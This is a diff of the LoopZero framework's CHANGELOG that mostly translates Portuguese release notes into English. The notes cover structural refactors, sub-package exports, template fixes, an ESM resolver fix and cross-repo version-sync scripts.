+**Architectural reconciliation (honest framing per Unbreakable Rule 3):** the T4.1 plan was authored from the architectural-review narrative ("23 classes to migrate to LoopZeroError") which **conflicts** with the G5 D3 ADR (`docs/migration/error-envelope-0-2-to-0-4.md`) that was SHIPPED earlier and is LIVE in production code. G5 D3 explicitly KEEPS class identities in place and translates to envelope at the wire boundary via `serverErrorToEnvelope()` — no invasive call-site rewrites. Under G5 D3, T4.1's true contract becomes envelope-coverage verification (NOT class deletion). The plan's AC#1 ("returns ≤6 classes after migration") is documented here as REINTERPRETED — it no longer applies under the boundary-translation architecture. AC#3 ("integration test passes for 29 error types") IS satisfied; AC#4 ("migration guide") already shipped via G5 (`docs/migration/error-envelope-0-2-to-0-4.md`).
 
 - **`tests/integration/envelope-wire-format-roundtrip.test.ts` NEW** — comprehensive contract test exercising ALL 29 Error classes through `serverErrorToEnvelope`. **36/36 GREEN.** Covers:
   - **Parity guard** (1 test) — catalog length === 29 (matches grep count of `^export class \w*Error`). Adding/removing an Error class without updating the test fails the parity assertion.
@@ -7697,7 +7697,7 @@ Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loo
 
 ### Changed (Plan loopzero-arch-gaps-implementation T2.6 — M6 vite-plugin/index.ts boy-scout refactor)
 
-Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loopzero-arch-gaps-implementation-plan.md) v1.2 Phase 2 T2.6. Pure structural refactor; ZERO behavior change. Closes M6 mecânico (vite-plugin/index.ts 635 LOC with `T2.1-T2.3 architecture-medium-deferrals` marker admitting refactor was incomplete). **CLOSES PHASE 2 (mecânicos M1-M6).** (#arch-gaps-implementation)
+Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loopzero-arch-gaps-implementation-plan.md) v1.2 Phase 2 T2.6. Pure structural refactor; ZERO behavior change. Closes M6 mechanical (vite-plugin/index.ts 635 LOC with `T2.1-T2.3 architecture-medium-deferrals` marker admitting refactor was incomplete). **CLOSES PHASE 2 (mechanical M1-M6).** (#arch-gaps-implementation)
 
 - **`packages/loopzero/src/vite-plugin/index.ts`** 635 LOC → **379 LOC** (40% reduction, below the < 400 LOC target). Becomes orchestrator threading state into 4 extracted hook bodies.
 - **4 NEW sibling extraction files** (each owns one Vite hook body):
@@ -7709,11 +7709,11 @@ Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loo
 - **EC-10 (Vite hook ordering side effects) HONORED:** every extracted body preserves the ORIGINAL invocation order — middleware `createActionMiddleware` BEFORE `createApiMiddleware`, `server.ws.on('loopzero:devtools:request-manifest')` BEFORE handler/HMR watchers, OpenAPI re-emit AFTER frontend HMR watcher registration, WS upgrade AFTER all watchers, shutdown cleanup AFTER everything. Documented inline in `configure-server-hook.ts` JSDoc.
 - **Imports cleaned in index.ts**: removed `existsSync`, `basename`, `broadcastRouteManifest`, `generateEntryServer`, `generateEntryClient`, `generateRouteManifest`, `scanRoutes`, `isRouteFile`, `CsrfReadinessStore`, `createActionMiddleware`, `createApiMiddleware`, `injectDevtoolsScript`, `DEVTOOLS_VIRTUAL_ID`, `DEVTOOLS_RESOLVED_ID`, `injectEntryClient`, `injectStylesheets`, `setupSsrDevMiddleware`, `setupWsUpgrade`, `buildServicesProxyConfig` — all moved into their respective hook extractions.
 - **Validation:** `pnpm typecheck` exit 0 (clean). `pnpm vitest run tests/unit/vite-plugin-*.test.ts tests/unit/server-routes-hmr.test.ts` → **8 files / 64 tests GREEN**. Lint clean (autofix resolved 5 unused-disable warnings post-extraction).
-- **EC-10 honest framing — dogfood-app dev/build/start full cycle DEFERRED:** plan T2.6 acceptance criteria adds "dogfood-app dev boot + HMR roundtrip + loopzero build + loopzero start full cycle reproduces comportamento idêntico ao pre-T2.6 (mesma sequence de hook invocations capturada via Vite plugin debug log)". This requires real dev-server execution which is impractical in the autonomous halt-loop (port allocation, network, file watchers across processes). The 64 unit/integration tests cover the hook-shape contract; the full-cycle dogfood is required for Phase 6 Dogfood QA pass.
+- **EC-10 honest framing — dogfood-app dev/build/start full cycle DEFERRED:** plan T2.6 acceptance criteria adds "dogfood-app dev boot + HMR roundtrip + loopzero build + loopzero start full cycle reproduces behavior identical to pre-T2.6 (same sequence of hook invocations captured via Vite plugin debug log)". This requires real dev-server execution which is impractical in the autonomous halt-loop (port allocation, network, file watchers across processes). The 64 unit/integration tests cover the hook-shape contract; the full-cycle dogfood is required for Phase 6 Dogfood QA pass.
 
 ### Changed (BREAKING) (Plan loopzero-arch-gaps-implementation T2.5 — M1 sub-package exports)
 
-Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loopzero-arch-gaps-implementation-plan.md) v1.2 Phase 2 T2.5. Hono-shape adoption per [ADR-0028 blueprint D4](docs/adr/0028-multi-runtime-strategy.md). Closes M1 mecânico (16 `export *` wildcards in `server/index.ts` violated ISP at package surface — 376 transitive exports for consumers wanting 6). (#arch-gaps-implementation)
+Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loopzero-arch-gaps-implementation-plan.md) v1.2 Phase 2 T2.5. Hono-shape adoption per [ADR-0028 blueprint D4](docs/adr/0028-multi-runtime-strategy.md). Closes M1 mechanical (16 `export *` wildcards in `server/index.ts` violated ISP at package surface — 376 transitive exports for consumers wanting 6). (#arch-gaps-implementation)
 
 - **15 new `package.json#exports` sub-paths** for `loopzero/server/<domain>` (previously umbrella-only): `server/agent`, `server/define`, `server/http`, `server/observability`, `server/plugins`, `server/rate-limit`, `server/realtime`, `server/scan`, `server/security`, `server/storage`, `server/webhook` (11 new) joining the existing 4 (`server/auth`, `server/cost`, `server/cron`, `server/jobs`).
 - **15 new tsup entries** matching the exports field — `dist/server/<domain>/index.{js,d.ts}` materialized at build time, mirroring the pattern already used for `server/auth/index` etc.
@@ -7730,7 +7730,7 @@ Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loo
 
 ### Changed (Plan loopzero-arch-gaps-implementation T2.4 — M3 devtools sub-organization)
 
-Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loopzero-arch-gaps-implementation-plan.md) v1.2 Phase 2 T2.4. Pure structural refactor; ZERO behavior change. Closes M3 mecânico (devtools/ root with 13 loose files mixing 5 concerns vs Astro `dev-toolbar/{apps,helpers,settings,toolbar,ui-library}` pattern). (#arch-gaps-implementation)
+Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loopzero-arch-gaps-implementation-plan.md) v1.2 Phase 2 T2.4. Pure structural refactor; ZERO behavior change. Closes M3 mechanical (devtools/ root with 13 loose files mixing 5 concerns vs Astro `dev-toolbar/{apps,helpers,settings,toolbar,ui-library}` pattern). (#arch-gaps-implementation)
 
 - **11 files moved** into 4 conceptual sub-folders (git history preserved):
   - `devtools/dom/` (3 files): `Overlay.tsx`, `entry.tsx`, `shadow-portal.tsx`
@@ -7753,7 +7753,7 @@ Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loo
 
 ### Changed (Plan loopzero-arch-gaps-implementation T2.3 — M2 config schemas split)
 
-Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loopzero-arch-gaps-implementation-plan.md) v1.2 Phase 2 T2.3. Pure structural split; ZERO behavior change at consumer call site. Closes M2 mecânico (config/schema.ts monolítico vs Astro `schemas/{base,refined,relative}.ts` pattern). (#arch-gaps-implementation)
+Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loopzero-arch-gaps-implementation-plan.md) v1.2 Phase 2 T2.3. Pure structural split; ZERO behavior change at consumer call site. Closes M2 mechanical (monolithic config/schema.ts vs Astro `schemas/{base,refined,relative}.ts` pattern). (#arch-gaps-implementation)
 
 - **`packages/loopzero/src/config/schema.ts`** 525 LOC → **292 LOC** (44% reduction). Becomes composer assembling `loopZeroConfigSchema` from per-concern primitives + re-exporting them for downstream consumers (15 adapter files / vite-plugin / generators / tests keep their existing imports).
 - **`packages/loopzero/src/config/schemas/` (NEW)** — 8 per-concern files:
@@ -7766,13 +7766,13 @@ Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loo
   - `storage.ts` (63 LOC) — StorageManager cluster (`tlsConfigSchema`, `serverConfigSchema`, postgres pool/database, `redisServerConfigSchema`, `storageSchema`, `StorageConfig` type)
   - `security.ts` (106 LOC) — `securityHeadersSchema`, `disallowedConfigSchema`, `corsSchema`, `securitySchema` (depends on `header-safe`)
   - `index.ts` (31 LOC) — barrel re-exporting all
-- **EC-9 ordem topológica respeitada**: leaf-most files (no intra-folder deps) created first (header-safe, format-error, rate-limit, upload, logging, cache, storage), then `security.ts` (depends on `header-safe`), then `index.ts` barrel.
+- **EC-9 topological order respected**: leaf-most files (no intra-folder deps) created first (header-safe, format-error, rate-limit, upload, logging, cache, storage), then `security.ts` (depends on `header-safe`), then `index.ts` barrel.
 - **Inline-embedded schemas KEPT in composer** (intentional, not lonely-folder smell): `agents`, `ui`, `devtools`, `jobs`, `openapi` — they exist ONLY as part of `loopZeroConfigSchema`'s root object shape; splitting would create files with single consumer (the composer itself) with no comprehension benefit. Closes M2 honestly — the visible win is the leaf concerns now have their own home.
 - **Validation:** `pnpm typecheck` exit 0 (clean). `pnpm vitest run tests/unit/{config-env,load-config,schema-distdir-refine,schema-format-error}.test.ts` → 4 files / 31 tests GREEN. Zero new regressions.
 
 ### Changed (Plan loopzero-arch-gaps-implementation T2.2 — M4 cli/commands/start/ subfolder)
 
-Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loopzero-arch-gaps-implementation-plan.md) v1.2 Phase 2 T2.2. Pure structural refactor; ZERO behavior change. Closes M4 mecânico (inconsistência interna — sibling `cli/commands/migrate/` JÁ era subfolder; `start*` files eram 7 flat). (#arch-gaps-implementation)
+Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loopzero-arch-gaps-implementation-plan.md) v1.2 Phase 2 T2.2. Pure structural refactor; ZERO behavior change. Closes M4 mechanical (internal inconsistency: sibling `cli/commands/migrate/` WAS ALREADY a subfolder; `start*` files were 7 flat). (#arch-gaps-implementation)
 
 - **8 files moved** into `packages/loopzero/src/cli/commands/start/` (git history preserved):
   - `start.ts` → `start/index.ts`
@@ -7792,7 +7792,7 @@ Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loo
 
 ### Changed (Plan loopzero-arch-gaps-implementation T2.1 — M5 lonely folders eliminated)
 
-Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loopzero-arch-gaps-implementation-plan.md) v1.2 Phase 2 T2.1. Pure structural refactor; ZERO behavior change. Closes M5 mecânico (architecture review consolidated finding). (#arch-gaps-implementation)
+Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loopzero-arch-gaps-implementation-plan.md) v1.2 Phase 2 T2.1. Pure structural refactor; ZERO behavior change. Closes M5 mechanical (architecture review consolidated finding). (#arch-gaps-implementation)
 
 - **`packages/loopzero/src/react-query/index.ts` → `packages/loopzero/src/client/react-query.ts`** (`git mv`-preserved history). The `loopzero/react-query` npm subpath export is preserved — `package.json#exports['./react-query']` continues to map to `./dist/react-query/index.js`; tsup entry key `'react-query/index'` source updated to new path. Internal relative imports inside the moved file fixed (`../client/react-query-adapter.js` → `./react-query-adapter.js`).
 - **`packages/loopzero/src/services/schema/schema.ts` → `packages/loopzero/src/services/schema.ts`** (`git mv`-preserved history). Zero external consumers; only `services/index.ts` and 4 sibling files inside `services/{adapters-bridge,runtime}/` needed import path updates (`../schema/schema.js` → `../schema.js`).
@@ -8008,7 +8008,7 @@ Closes the FE↔BE triple of Onda 1 (G1 routes + G2 OpenAPI emit + G3 actions). 
 
 - **T0.1** — pre-flight verification audit (`docs/audit/0.3.0-preflight-2026-06-02.md`). schema.ts:191 csrf default, schema.ts:125 cspMode default, csrf-multi-header chain order confirmed at HEAD.
 - **T1.1** — `## Rollback` section expanded with `### Opt-out via config flag` + literal `csrf: 'warn'` config example. Canonical anchor `#rollback` preserved (EC-1+EC-2 absorbed: no duplicate heading).
-- **T1.2** — [`docs/adr/0023-csp-csrf-in-house-aligned-with-peers.md`](docs/adr/0023-csp-csrf-in-house-aligned-with-peers.md) (NEW; MADR 3.0). Locks Inquebrável §9 exception via blueprint Q3 confirming-negative (0/0/0/0 zod-to-* deps across Next.js/SvelteKit/Astro/Remix).
+- **T1.2** — [`docs/adr/0023-csp-csrf-in-house-aligned-with-peers.md`](docs/adr/0023-csp-csrf-in-house-aligned-with-peers.md) (NEW; MADR 3.0). Locks Unbreakable §9 exception via blueprint Q3 confirming-negative (0/0/0/0 zod-to-* deps across Next.js/SvelteKit/Astro/Remix).
 - **T1.3** — `loopzero check --upgrade-readiness 0.3` scanner emits migration-guide URL on success + violations paths. EC-7 insertion-point pinned to after no-violations message.
 - **T2.1** — [`tests/e2e/csp-blocks-external-script.spec.ts`](tests/e2e/csp-blocks-external-script.spec.ts) (NEW) mirror SvelteKit pattern: sidecar HTTP server localhost:9988 + fixture `ssr-basic/app/csp-test/page.tsx` + Playwright project port 3493. 2/2 GREEN proves CSP enforce blocks externally-injected script.
 - **T3.1** — `### Changed (0.3.0 cohort, 2026-06-02)` subsection added per Astro v6 URL pattern (every breaking entry ends with `([0.3.0 migration guidance](...))`). Anchor matching test.
@@ -8038,36 +8038,36 @@ Closes the FE↔BE triple of Onda 1 (G1 routes + G2 OpenAPI emit + G3 actions). 
 
 ### Added (dogfood-fixes-and-coverage-expansion T2.1 + T2.2 + T2.3, 2026-05-28)
 
-**DX hygiene em 5 templates** — resolve EC-S6 (sem scripts), EC-S7 (Node version), EC-S8 (favicon 404):
+**DX hygiene in 5 templates**: fixes EC-S6 (no scripts), EC-S7 (Node version), EC-S8 (favicon 404):
 
-- **Scripts**: 5 templates (default/dashboard/api-only/postgres/saas) agora têm `dev`, `build`, `start`, `typecheck` declarados em `package.json.tmpl`. Stranger não precisa adivinhar como buildar pra prod.
-- **`.nvmrc`**: 5 templates ganham `.nvmrc` com `22.12` — nvm/fnm/volta respect automaticamente, evita boot com Node antigo.
-- **`public/favicon.ico`**: 5 templates ganham favicon ICO 16x16 (1019 bytes) — resolve 404 cosmético em `GET /favicon.ico`.
-- **drizzle-kit em postgres/saas**: confirmado em devDeps (EC-10 SHOULD TEST coberto) — db:push funciona pra stranger.
-- **Test**: `tests/unit/all-templates-dx-hygiene.test.ts` (NEW, 37 BDD it()) — gate CI permanente.
+- **Scripts**: 5 templates (default/dashboard/api-only/postgres/saas) now declare `dev`, `build`, `start`, `typecheck` in `package.json.tmpl`. A stranger no longer has to guess how to build for prod.
+- **`.nvmrc`**: 5 templates get `.nvmrc` with `22.12`. nvm/fnm/volta respect it automatically, which avoids booting on an old Node.
+- **`public/favicon.ico`**: 5 templates get a 16x16 ICO favicon (1019 bytes), which fixes the cosmetic 404 on `GET /favicon.ico`.
+- **drizzle-kit in postgres/saas**: confirmed in devDeps (EC-10 SHOULD TEST covered), so db:push works for a stranger.
+- **Test**: `tests/unit/all-templates-dx-hygiene.test.ts` (NEW, 37 BDD it()), a permanent CI gate.
 
 ### Fixed (dogfood-fixes-and-coverage-expansion T1.2 + T1.4, 2026-05-28)
 
-**EC-S4 root cause RESOLVIDO** — `<Page />` não hidratava (UI invisível) em fixtures + scaffold publicado. Identificado empiricamente via Chrome DevTools MCP: `Error: useTheme must be used inside <ThemeProvider>` no console — auto-inject de `<LoopZeroUIProvider>` falhava silently porque `detectLoopZeroUI()` retornava `enabled: false`.
+**EC-S4 root cause RESOLVED**: `<Page />` did not hydrate (invisible UI) in fixtures + the published scaffold. Identified empirically via Chrome DevTools MCP: `Error: useTheme must be used inside <ThemeProvider>` in the console. The `<LoopZeroUIProvider>` auto-inject failed silently because `detectLoopZeroUI()` returned `enabled: false`.
 
-- **`packages/loopzero/src/vite-plugin/loopzeroui-detect.ts`** — defaultResolver refatorado: substituído `localRequire.resolve(specifier, { paths: [projectRoot] })` (que falha em ESM-only packages com `ERR_PACKAGE_PATH_NOT_EXPORTED`) por filesystem walk que LÊ `exports[subpath]` do package.json e resolve para path mapeado (e.g., `loopzero-ui/styles.css` → `dist/styles.css` via exports field). Mantém fallback `dist/<subpath>` se exports field ausente (compat). D13 invariante (ADR 0021) ESM-only confirmed + gated.
-- **`packages/loopzero/src/vite-plugin/auto-detect.ts`** — `resolvePackageJson` + `fallbackProbe` refatorados para filesystem walk puro (sem `createRequire`/`require.resolve`). D13 invariante respected.
-- **`tests/integration/no-require-on-esm-only-deps.test.ts`** — (NEW) Gate CI permanente (2 BDD it()): (a) nenhum require/require.resolve hardcoded em `loopzero-ui`; (b) UI-touching files (`loopzeroui-detect`, `auto-detect`, `integrate-ui`, `inject-stylesheets`) zero `createRequire(import.meta.url)`. Previne regressão sistematicamente.
-- **`tests/e2e/scaffold-page-hydrates.spec.ts`** — (NEW) Required CI check Playwright spec (4 BDD it()): valida `<header>`, `<main>`, `<textarea>` hidratam + zero hydration errors + brand "LoopZero Agent" no DOM + body não-vazio. EC-S4 regression gate **permanente** independente de Chrome MCP.
-- **`playwright.config.ts`** — projeto `scaffold-page-hydrates` (port 3471, reusa fixture template-default).
-- **Tests pre-existentes preservados** — `vite-plugin-loopzeroui-detect.test.ts` 13/13 GREEN pós-refactor (backward compat).
+- **`packages/loopzero/src/vite-plugin/loopzeroui-detect.ts`**: defaultResolver refactored. Replaced `localRequire.resolve(specifier, { paths: [projectRoot] })` (which fails on ESM-only packages with `ERR_PACKAGE_PATH_NOT_EXPORTED`) with a filesystem walk that READS `exports[subpath]` from package.json and resolves to the mapped path (e.g., `loopzero-ui/styles.css` → `dist/styles.css` via the exports field). Keeps the `dist/<subpath>` fallback when the exports field is missing (compat). D13 invariant (ADR 0021) ESM-only confirmed + gated.
+- **`packages/loopzero/src/vite-plugin/auto-detect.ts`**: `resolvePackageJson` + `fallbackProbe` refactored to a pure filesystem walk (no `createRequire`/`require.resolve`). D13 invariant respected.
+- **`tests/integration/no-require-on-esm-only-deps.test.ts`**: (NEW) permanent CI gate (2 BDD it()): (a) no hardcoded require/require.resolve on `loopzero-ui`; (b) UI-touching files (`loopzeroui-detect`, `auto-detect`, `integrate-ui`, `inject-stylesheets`) have zero `createRequire(import.meta.url)`. Prevents regression systematically.
+- **`tests/e2e/scaffold-page-hydrates.spec.ts`**: (NEW) required CI check Playwright spec (4 BDD it()): checks that `<header>`, `<main>`, `<textarea>` hydrate + zero hydration errors + brand "LoopZero Agent" in the DOM + non-empty body. **Permanent** EC-S4 regression gate, independent of Chrome MCP.
+- **`playwright.config.ts`**: `scaffold-page-hydrates` project (port 3471, reuses the template-default fixture).
+- **Pre-existing tests preserved**: `vite-plugin-loopzeroui-detect.test.ts` 13/13 GREEN after the refactor (backward compat).
 - **Plan reference:** [`dogfood-fixes-and-coverage-expansion-plan.md`](../.claude/knowledge-base/plans/dogfood-fixes-and-coverage-expansion-plan.md) v1.1 T1.2 + T1.4.
 
 ### Added (cross-repo-integration-coesao, 2026-05-28)
 
 **Closes 3 friction points between loopzero ↔ loopzero-sdk ↔ loopzero-ui.** Plan: [`.claude/knowledge-base/plans/cross-repo-integration-coesao-plan.md`](../.claude/knowledge-base/plans/cross-repo-integration-coesao-plan.md). ADRs: [`docs/adr/0018`](docs/adr/0018-getloopscale-ui-vite-plugin-contract-versionado.md) + [`0019`](docs/adr/0019-template-version-sync-source-of-truth.md) + [`0020`](docs/adr/0020-cross-repo-workspace-link-opt-in.md).
 
-- **T1.1** — `loopzero-ui` declarado como `peerDependency` opcional (`^0.11.0-next.0`, alinhado à versão publicada no npm) em `packages/loopzero/package.json` para tornar o contrato cross-repo explícito e ativar warnings nativos do pnpm em mismatches (#cross-repo-coesao). Range fechado caret pre-release força bump explícito quando UI sobe minor (próximo bump será `^0.12.0-next.0` quando UI publicar). Tests: `tests/unit/package-json-peerdep-getloopscale-ui.test.ts` (3 BDD) + `tests/integration/peerdep-optional-warn-behavior.test.ts` (EC-4 pnpm CLI availability guard).
-- **T1.2** — Contract test cross-repo consumer-side em `tests/integration/contract-getloopscale-ui-vite-plugin.test.ts` (7 it() — 5 CT-N do contrato + precondition + EC-7 hoist guard). Executa contra `dist/vite-plugin.js` real resolvido via fixture `loopzeroui-autoinject` (UI fica fora do workspace default por ADR 0020, então não está em `packages/loopzero/node_modules`). EC-7 implementa `satisfiesCaretPrerelease` inline (evita +1 dep `semver`).
-- **T1.3** (loopzero-ui mirror, ver `loopzero-ui/CHANGELOG.md`) — Contract test producer-side com `prepublishOnly` gate.
-- **T2.1 (incl. fix EC-12 segunda iteração)** — `scripts/sync-template-versions.mjs` + `scripts/sync-template-versions.d.mts` (declaração de tipos pra que o unit test importe sem TS7016) + scripts `pnpm sync:templates` (write) + `pnpm check:templates` (check, default). Source-of-truth: `packages/loopzero/package.json:version` para `loopzero`, `pnpm-lock.yaml` para `loopzero-sdk`/`loopzero-ui`, com fallback para sibling `package.json` quando dep é workspace-linked (caso do SDK). Walk recursivo 2 níveis cobre `services/agent-{node,python}` (EC-2 fix). EC-3 (`workspace:*` ignorado) + EC-4 (dep ausente ignorada) cobertos. Hook `version-packages` agora encadeia `changeset version && pnpm sync:templates`. Templates corrigidos: 4 entradas drift de `loopzero@^0.1.0-alpha.{1,4}` → `^0.1.0-alpha.5` + 1 de `loopzero-sdk@^1.0.0` → `^1.1.0`. Tests: `tests/unit/sync-template-versions.test.ts` (8 BDD).
-- **T2.2** — `.github/workflows/ci.yml` lint job ganha step `pnpm check:templates` (ADR 0019 gate). `.githooks/pre-commit` reescrito com 4 GATEs explícitos: GATE 0 (loopzero-ui link guard via `.bak` check, EC-3 fix), GATE 1 (secret scan), GATE 2 (lint-staged), GATE 3 (`check:templates` se arquivos de versão modificados). Ordem EC-3 obrigatória: link guard ANTES de check:templates — evita falso-positivo de drift quando lockfile tem `link:../loopzero-ui`.
-- **T3.1** — Workspace-link opt-in para cross-repo dev com `loopzero-ui` (ADR 0020). Novo arquivo `pnpm-workspace.linked-ui.yaml` (inerte por default). Scripts `pnpm loopzero-ui:link` (com guards: sibling exists, `dist/vite-plugin.js` exists per EC-5, no `.bak` already) e `pnpm loopzero-ui:unlink` (restaura .bak idempotent). `.gitignore` cobre `pnpm-workspace.yaml.bak`. `CONTRIBUTING.md` ganha seção "Cross-repo dev: linking loopzero-ui" com fluxo de 4 passos + cuidados EC-9 (one terminal/checkout) + EC-10 (two repos = two commits) + EC-link-9 (Ctrl+C recovery) + tabela documentando assimetria intencional SDK linked-default vs UI linked-opt-in. Tests: `tests/integration/loopzero-ui-link-flow.test.ts` (7 BDD cobrindo guards 1/2/3, succeed path, unlink idempotência, EC-3 hook ordering).
+- **T1.1**: `loopzero-ui` declared as an optional `peerDependency` (`^0.11.0-next.0`, aligned with the version published on npm) in `packages/loopzero/package.json` to make the cross-repo contract explicit and turn on pnpm's native warnings on mismatches (#cross-repo-coesao). The closed caret pre-release range forces an explicit bump when the UI moves a minor (the next bump will be `^0.12.0-next.0` when the UI publishes). Tests: `tests/unit/package-json-peerdep-getloopscale-ui.test.ts` (3 BDD) + `tests/integration/peerdep-optional-warn-behavior.test.ts` (EC-4 pnpm CLI availability guard).
+- **T1.2**: consumer-side cross-repo contract test in `tests/integration/contract-getloopscale-ui-vite-plugin.test.ts` (7 it(): 5 contract CT-N + precondition + EC-7 hoist guard). Runs against the real `dist/vite-plugin.js` resolved via the `loopzeroui-autoinject` fixture (the UI stays outside the default workspace per ADR 0020, so it is not in `packages/loopzero/node_modules`). EC-7 implements `satisfiesCaretPrerelease` inline (avoids +1 `semver` dep).
+- **T1.3** (loopzero-ui mirror, see `loopzero-ui/CHANGELOG.md`): producer-side contract test with a `prepublishOnly` gate.
+- **T2.1 (incl. EC-12 fix, second iteration)**: `scripts/sync-template-versions.mjs` + `scripts/sync-template-versions.d.mts` (type declaration so the unit test imports without TS7016) + scripts `pnpm sync:templates` (write) + `pnpm check:templates` (check, default). Source of truth: `packages/loopzero/package.json:version` for `loopzero`, `pnpm-lock.yaml` for `loopzero-sdk`/`loopzero-ui`, with a fallback to the sibling `package.json` when the dep is workspace-linked (the SDK case). A 2-level recursive walk covers `services/agent-{node,python}` (EC-2 fix). EC-3 (`workspace:*` ignored) + EC-4 (missing dep ignored) covered. The `version-packages` hook now chains `changeset version && pnpm sync:templates`. Templates fixed: 4 drift entries from `loopzero@^0.1.0-alpha.{1,4}` → `^0.1.0-alpha.5` + 1 from `loopzero-sdk@^1.0.0` → `^1.1.0`. Tests: `tests/unit/sync-template-versions.test.ts` (8 BDD).
+- **T2.2**: the `.github/workflows/ci.yml` lint job gets a `pnpm check:templates` step (ADR 0019 gate). `.githooks/pre-commit` rewritten with 4 explicit GATEs: GATE 0 (loopzero-ui link guard via `.bak` check, EC-3 fix), GATE 1 (secret scan), GATE 2 (lint-staged), GATE 3 (`check:templates` if version files changed). EC-3 order is mandatory: link guard BEFORE check:templates, which avoids a false-positive drift when the lockfile has `link:../loopzero-ui`.
+- **T3.1**: opt-in workspace link for cross-repo dev with `loopzero-ui` (ADR 0020). New file `pnpm-workspace.linked-ui.yaml` (inert by default). Scripts `pnpm loopzero-ui:link` (with guards: sibling exists, `dist/vite-plugin.js` exists per EC-5, no `.bak` already) and `pnpm loopzero-ui:unlink` (restores .bak, idempotent). `.gitignore` covers `pnpm-workspace.yaml.bak`. `CONTRIBUTING.md` gets a "Cross-repo dev: linking loopzero-ui" section with a 4-step flow + EC-9 caveats (one terminal/checkout) + EC-10 (two repos = two commits) + EC-link-9 (Ctrl+C recovery) + a table documenting the intentional asymmetry SDK linked-default vs UI linked-opt-in. Tests: `tests/integration/loopzero-ui-link-flow.test.ts` (7 BDD covering guards 1/2/3, succeed path, unlink idempotency, EC-3 hook ordering).
 
 ### Added (0.5.0 prereqs — R0.5.2 + R0.5.3, 2026-05-28)
 
